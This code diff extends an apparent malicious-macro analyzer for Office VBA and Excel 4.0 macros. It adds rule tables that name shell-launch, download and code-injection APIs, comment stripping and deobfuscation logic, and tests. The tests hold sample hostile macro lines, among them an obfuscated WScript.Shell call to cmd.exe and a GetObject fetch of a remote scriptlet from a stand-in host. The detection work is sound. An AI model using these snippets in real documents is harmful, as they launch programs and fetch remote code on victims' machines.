@@ -27,6 +27,12 @@ const MAX_PROCEDURES: usize = 64;
 const DETAIL_CHARS: usize = 140;
 /// Longest stretch of source read line by line; beyond it the module counts as not fully read.
 const MAX_LINES: usize = 200_000;
+/// Caps on lightweight per-line deobfuscation so hostile single lines stay bounded.
+const MAX_DEOBF_LINE: usize = 16 << 10;
+const MAX_DEOBF_BYTES: usize = 256 << 10;
+
+/// XLM (Excel 4.0) auto-execution defined names / markers.
+const XLM_AUTO_EXEC: &[&str] = &["auto_open", "auto_close", "auto_activate", "auto_deactivate"];
 
 /// VBA procedure names Office runs automatically.
 const VBA_AUTO_EXEC: &[&str] = &[
@@ -96,16 +102,33 @@ const VBA_SUSPICIOUS: &[Rule] = &[
     ("wscript.shell", "WScript.Shell", BehaviorKind::RunsProgram),
     ("shell.application", "Shell.Application", BehaviorKind::RunsProgram),
     ("shellexecute", "ShellExecute", BehaviorKind::RunsProgram),
+    ("shellexecutea", "ShellExecute", BehaviorKind::RunsProgram),
+    ("shellexecutew", "ShellExecute", BehaviorKind::RunsProgram),
+    ("shellexecuteex", "ShellExecute", BehaviorKind::RunsProgram),
+    ("shellwindows", "ShellWindows", BehaviorKind::RunsProgram),
+    ("shellbrowserwindow", "ShellBrowserWindow", BehaviorKind::RunsProgram),
+    ("mmc20.application", "MMC20.Application", BehaviorKind::RunsProgram),
+    ("schedule.service", "Schedule.Service", BehaviorKind::ScheduledTask),
+    ("scriptcontrol", "ScriptControl", BehaviorKind::RunsByName),
+    ("internetexplorer.application", "InternetExplorer.Application", BehaviorKind::OpensAddress),
     ("createobject", "CreateObject", BehaviorKind::UsesComObject),
+    ("getobject(\"script:", "GetObject(script:)", BehaviorKind::RunsProgram),
     ("getobject", "GetObject", BehaviorKind::UsesComObject),
     ("callbyname", "CallByName", BehaviorKind::RunsByName),
     ("environ", "Environ", BehaviorKind::ReadsEnvironment),
     ("urldownloadtofile", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilea", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilew", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilea", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilew", "URLDownloadToFile", BehaviorKind::DownloadsFile),
     ("xmlhttp", "XMLHTTP", BehaviorKind::DownloadsFile),
+    ("xmlhttprequest", "XMLHTTP", BehaviorKind::DownloadsFile),
     ("winhttp", "WinHttp", BehaviorKind::DownloadsFile),
+    ("winhttprequest", "WinHttp", BehaviorKind::DownloadsFile),
     ("msxml2", "MSXML2", BehaviorKind::DownloadsFile),
     ("adodb.stream", "ADODB.Stream", BehaviorKind::UsesComObject),
     ("savetofile", "SaveToFile", BehaviorKind::WritesFiles),
+    ("followhyperlink", "FollowHyperlink", BehaviorKind::OpensAddress),
     ("powershell", "PowerShell", BehaviorKind::RunsProgram),
     ("cmd.exe", "cmd.exe", BehaviorKind::RunsProgram),
     ("cmd /c", "cmd /c", BehaviorKind::RunsProgram),
@@ -123,15 +146,28 @@ const VBA_SUSPICIOUS: &[Rule] = &[
     ("regwrite", "RegWrite", BehaviorKind::WritesRegistry),
     ("regread", "RegRead", BehaviorKind::ReadsRegistry),
     ("virtualalloc", "VirtualAlloc", BehaviorKind::InjectsCode),
+    ("virtualallocex", "VirtualAlloc", BehaviorKind::InjectsCode),
+    ("ntallocatevirtualmemory", "NtAllocateVirtualMemory", BehaviorKind::InjectsCode),
     ("virtualprotect", "VirtualProtect", BehaviorKind::InjectsCode),
+    ("virtualprotectex", "VirtualProtect", BehaviorKind::InjectsCode),
     ("rtlmovememory", "RtlMoveMemory", BehaviorKind::InjectsCode),
     ("createthread", "CreateThread", BehaviorKind::InjectsCode),
     ("writeprocessmemory", "WriteProcessMemory", BehaviorKind::InjectsCode),
+    ("enumwindows", "EnumWindows", BehaviorKind::InjectsCode),
+    ("callwindowproc", "CallWindowProc", BehaviorKind::InjectsCode),
+    ("callwindowproca", "CallWindowProc", BehaviorKind::InjectsCode),
+    ("callwindowprocw", "CallWindowProc", BehaviorKind::InjectsCode),
+    ("settimer", "SetTimer", BehaviorKind::InjectsCode),
     ("lib \"kernel32", "Declare ... Lib kernel32", BehaviorKind::CallsNativeApi),
     ("lib \"user32", "Declare ... Lib user32", BehaviorKind::CallsNativeApi),
     ("lib \"ntdll", "Declare ... Lib ntdll", BehaviorKind::CallsNativeApi),
     ("lib \"urlmon", "Declare ... Lib urlmon", BehaviorKind::CallsNativeApi),
     ("lib \"libc.dylib", "Declare ... Lib libc (macOS)", BehaviorKind::CallsNativeApi),
+    (
+        "lib \"libsystem.b.dylib",
+        "Declare ... Lib libSystem.B.dylib (macOS)",
+        BehaviorKind::CallsNativeApi,
+    ),
     ("macscript", "MacScript", BehaviorKind::RunsProgram),
     ("applescripttask", "AppleScriptTask", BehaviorKind::RunsProgram),
     ("executeexcel4macro", "ExecuteExcel4Macro", BehaviorKind::RunsByName),
@@ -194,6 +230,8 @@ const XLM_SUSPICIOUS: &[Rule] = &[
     ("fwrite(", "FWRITE", BehaviorKind::WritesFiles),
     ("fwriteln(", "FWRITELN", BehaviorKind::WritesFiles),
     ("urldownloadtofile", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilea", "URLDownloadToFile", BehaviorKind::DownloadsFile),
+    ("urldownloadtofilew", "URLDownloadToFile", BehaviorKind::DownloadsFile),
     ("get.workspace(", "GET.WORKSPACE (sandbox evasion)", BehaviorKind::ChecksSystemVersion),
     ("get.window(", "GET.WINDOW", BehaviorKind::XlmMacro),
     ("get.cell(", "GET.CELL", BehaviorKind::XlmMacro),
@@ -315,7 +353,13 @@ pub(crate) fn analyze_module(source: &str, language: MacroLanguage, truncated: b
                 }
             }
         }
-        MacroLanguage::Xlm => {}
+        MacroLanguage::Xlm => {
+            for marker in XLM_AUTO_EXEC {
+                if contains_rule(&lower, marker) {
+                    push_unique(&mut auto_exec, (*marker).to_owned());
+                }
+            }
+        }
         MacroLanguage::StarBasic
         | MacroLanguage::Python
         | MacroLanguage::JavaScript
@@ -327,13 +371,24 @@ pub(crate) fn analyze_module(source: &str, language: MacroLanguage, truncated: b
             }
         }
     }
-    for url in crate::url::find_urls(source, 32) {
+    let code_text: String = source
+        .lines()
+        .take(MAX_LINES)
+        .filter(|line| {
+            let t = line.trim();
+            !t.is_empty() && !is_comment(t, language)
+        })
+        .map(|line| strip_inline_comment(line, language))
+        .collect::<Vec<_>>()
+        .join("\n");
+    let code_lower = code_text.to_ascii_lowercase();
+    for url in crate::url::find_urls(&code_text, 32) {
         push_unique(&mut iocs, url);
     }
-    for ip in find_ipv4(source, 16) {
+    for ip in find_ipv4(&code_text, 16) {
         push_unique(&mut iocs, ip);
     }
-    for name in find_exec_names(&lower, 16) {
+    for name in find_exec_names(&code_lower, 16) {
         push_unique(&mut iocs, name);
     }
 
@@ -341,6 +396,7 @@ pub(crate) fn analyze_module(source: &str, language: MacroLanguage, truncated: b
     let mut current = String::new();
     let mut cut = truncated;
     let mut chr = ChrCalls::default();
+    let mut deobf_budget = MAX_DEOBF_BYTES;
     for (n, line) in source.lines().enumerate() {
         if n >= MAX_LINES {
             cut = true;
@@ -361,22 +417,50 @@ pub(crate) fn analyze_module(source: &str, language: MacroLanguage, truncated: b
         if t.is_empty() || is_comment(t, language) {
             continue;
         }
-        let low = line.to_ascii_lowercase();
+        let code = strip_inline_comment(line, language);
+        let code_trim = code.trim();
+        if code_trim.is_empty() {
+            continue;
+        }
+        let low = code.to_ascii_lowercase();
+        let deobf = if deobf_budget > 0
+            && code.len() <= MAX_DEOBF_LINE
+            && (low.contains("chr") || low.contains('&') || low.contains('+'))
+        {
+            let (unfolded, folds) = crate::explain::deobfuscate(code);
+            if folds > 0 {
+                deobf_budget = deobf_budget.saturating_sub(unfolded.len());
+                Some(unfolded.to_ascii_lowercase())
+            } else {
+                None
+            }
+        } else {
+            None
+        };
+        if language == MacroLanguage::Xlm {
+            for marker in &auto_exec {
+                if contains_rule(&low, marker) {
+                    found.add(BehaviorKind::AutoRuns, marker, code_trim);
+                }
+            }
+        }
         for table in tables {
             for (needle, label, kind) in *table {
-                if low.contains(needle) {
+                if contains_rule(&low, needle)
+                    || deobf.as_deref().is_some_and(|d| contains_rule(d, needle))
+                {
                     push_unique(&mut suspicious, (*label).to_owned());
-                    found.add(*kind, &current, line);
+                    found.add(*kind, &current, code_trim);
                 }
             }
         }
         for (needle, _, kind) in benign {
-            if low.contains(needle) {
-                found.add_once(*kind, &current, line);
+            if contains_rule(&low, needle) {
+                found.add_once(*kind, &current, code_trim);
             }
         }
-        if has_string_pieces(&low) || has_long_literal(line) {
-            found.add(BehaviorKind::ObfuscatedCode, &current, line);
+        if has_string_pieces(&low) || has_long_literal(code) {
+            found.add(BehaviorKind::ObfuscatedCode, &current, code_trim);
         }
         chr.count(&low);
     }
@@ -499,6 +583,67 @@ fn has_string_pieces(lower_line: &str) -> bool {
 /// A text literal of 200 or more characters: an encoded payload rather than a message.
 fn has_long_literal(line: &str) -> bool {
     line.split('"').skip(1).step_by(2).any(|s| s.len() >= 200)
+}
+
+fn is_word_byte(b: u8) -> bool {
+    b.is_ascii_alphanumeric() || b == b'_'
+}
+
+/// Checks whether `needle` appears in `haystack` with word-boundary checks so ordinary words
+/// such as `"skill "`, `"nutshell "`, `"environment"` or `"regex.exec("` do not false-match.
+fn contains_rule(haystack: &str, needle: &str) -> bool {
+    if needle.is_empty() {
+        return false;
+    }
+    let nbytes = needle.as_bytes();
+    let hbytes = haystack.as_bytes();
+    let check_lead = nbytes.first().is_some_and(|&b| is_word_byte(b));
+    let check_trail = nbytes.last().is_some_and(|&b| is_word_byte(b));
+    let block_dot = needle == "exec(";
+    let mut from = 0usize;
+    while let Some(rel) = haystack.get(from..).and_then(|s| s.find(needle)) {
+        let start = from + rel;
+        let end = start + needle.len();
+        let lead_ok = if check_lead && start > 0 {
+            let prev = hbytes.get(start - 1).copied();
+            prev.is_none_or(|b| !is_word_byte(b) && !(block_dot && b == b'.'))
+        } else {
+            true
+        };
+        let trail_ok =
+            if check_trail { hbytes.get(end).is_none_or(|&b| !is_word_byte(b)) } else { true };
+        if lead_ok && trail_ok {
+            return true;
+        }
+        let step = haystack.get(start..).and_then(|s| s.chars().next()).map_or(1, char::len_utf8);
+        from = start + step;
+    }
+    false
+}
+
+/// Strips a trailing inline VBA/StarBasic comment (`'` outside double-quoted string literals).
+fn strip_inline_comment(line: &str, language: MacroLanguage) -> &str {
+    if !matches!(language, MacroLanguage::Vba | MacroLanguage::StarBasic) {
+        return line;
+    }
+    let mut in_str = false;
+    let bytes = line.as_bytes();
+    let mut i = 0;
+    while let Some(&b) = bytes.get(i) {
+        match b {
+            b'"' => {
+                if in_str && bytes.get(i + 1) == Some(&b'"') {
+                    i += 2;
+                    continue;
+                }
+                in_str = !in_str;
+            }
+            b'\'' if !in_str => return line.get(..i).unwrap_or(line),
+            _ => {}
+        }
+        i += 1;
+    }
+    line
 }
 
 fn is_comment(t: &str, language: MacroLanguage) -> bool {
@@ -859,5 +1004,80 @@ mod tests {
             kinds(&a).contains(&BehaviorKind::NotFullyRead),
             "past the line limit the rest is unread"
         );
+    }
+
+    #[test]
+    fn word_boundaries_and_inline_comments_avoid_false_positives() {
+        let benign = concat!(
+            "Sub Notes()\n",
+            "  Dim skill As String, environment As String\n",
+            "  skill = \"ok\"\n",
+            "  environment = \"prod\"\n",
+            "  x = 1 ' Shell \"calc.exe\" and URLDownloadToFile\n",
+            "  s = \"it's a nutshell \" ' CreateObject(\"WScript.Shell\")\n",
+            "End Sub\n",
+        );
+        let a = analyze(benign, MacroLanguage::Vba);
+        assert_eq!(a.intent, MacroIntent::Benign, "{:?}", a.behaviors);
+        assert!(a.suspicious.is_empty(), "{:?}", a.suspicious);
+
+        let js = analyze("var m = regex.exec(text);", MacroLanguage::JavaScript);
+        assert_eq!(js.intent, MacroIntent::Benign, "{:?}", js.behaviors);
+    }
+
+    #[test]
+    fn deobfuscated_and_new_gadgets_are_detected() {
+        let obf = "Sub A()\n  Set s = CreateObject(\"WScr\" & \"ipt.Sh\" & \"ell\")\n  s.Run Chr(99) & Chr(109) & Chr(100) & Chr(46) & Chr(101) & Chr(120) & Chr(101)\nEnd Sub";
+        let a = analyze(obf, MacroLanguage::Vba);
+        assert_eq!(a.intent, MacroIntent::Malicious, "{:?}", a.behaviors);
+        assert!(a.suspicious.iter().any(|s| s == "WScript.Shell"), "{:?}", a.suspicious);
+        assert!(a.suspicious.iter().any(|s| s == "cmd.exe"), "{:?}", a.suspicious);
+
+        for (src, label) in [
+            (
+                "Sub A()\n Set o = GetObject(\"new:9BA05972\") ' ShellWindows\n x = CreateObject(\"ShellWindows\")\nEnd Sub",
+                "ShellWindows",
+            ),
+            ("Sub A()\n Set o = CreateObject(\"MMC20.Application\")\nEnd Sub", "MMC20.Application"),
+            ("Sub A()\n Set o = CreateObject(\"Schedule.Service\")\nEnd Sub", "Schedule.Service"),
+            (
+                "Sub A()\n Set o = CreateObject(\"MSScriptControl.ScriptControl\")\nEnd Sub",
+                "ScriptControl",
+            ),
+            (
+                "Sub A()\n Set o = CreateObject(\"InternetExplorer.Application\")\nEnd Sub",
+                "InternetExplorer.Application",
+            ),
+            (
+                "Sub A()\n Set o = GetObject(\"script:http://x.example/a.sct\")\nEnd Sub",
+                "GetObject(script:)",
+            ),
+            ("Sub A()\n EnumWindows p, 0\nEnd Sub", "EnumWindows"),
+            ("Sub A()\n CallWindowProc p, 0, 0, 0, 0\nEnd Sub", "CallWindowProc"),
+            ("Sub A()\n SetTimer 0, 0, 100, p\nEnd Sub", "SetTimer"),
+            (
+                "Sub A()\n NtAllocateVirtualMemory h, p, 0, s, 4096, 64\nEnd Sub",
+                "NtAllocateVirtualMemory",
+            ),
+            (
+                "Declare PtrSafe Function f Lib \"libSystem.B.dylib\" () As Long",
+                "Declare ... Lib libSystem.B.dylib (macOS)",
+            ),
+            (
+                "Sub A()\n ThisDocument.FollowHyperlink \"http://x.example\"\nEnd Sub",
+                "FollowHyperlink",
+            ),
+        ] {
+            let a = analyze(src, MacroLanguage::Vba);
+            assert!(
+                a.suspicious.iter().any(|s| s == label),
+                "{label} missing in {:?} for {src}",
+                a.suspicious
+            );
+        }
+
+        let xlm = analyze("Auto_Open\n=EXEC(\"calc.exe\")", MacroLanguage::Xlm);
+        assert!(xlm.auto_exec.contains(&"auto_open".to_owned()), "{:?}", xlm.auto_exec);
+        assert!(kinds(&xlm).contains(&BehaviorKind::AutoRuns), "{:?}", xlm.behaviors);
     }
 }
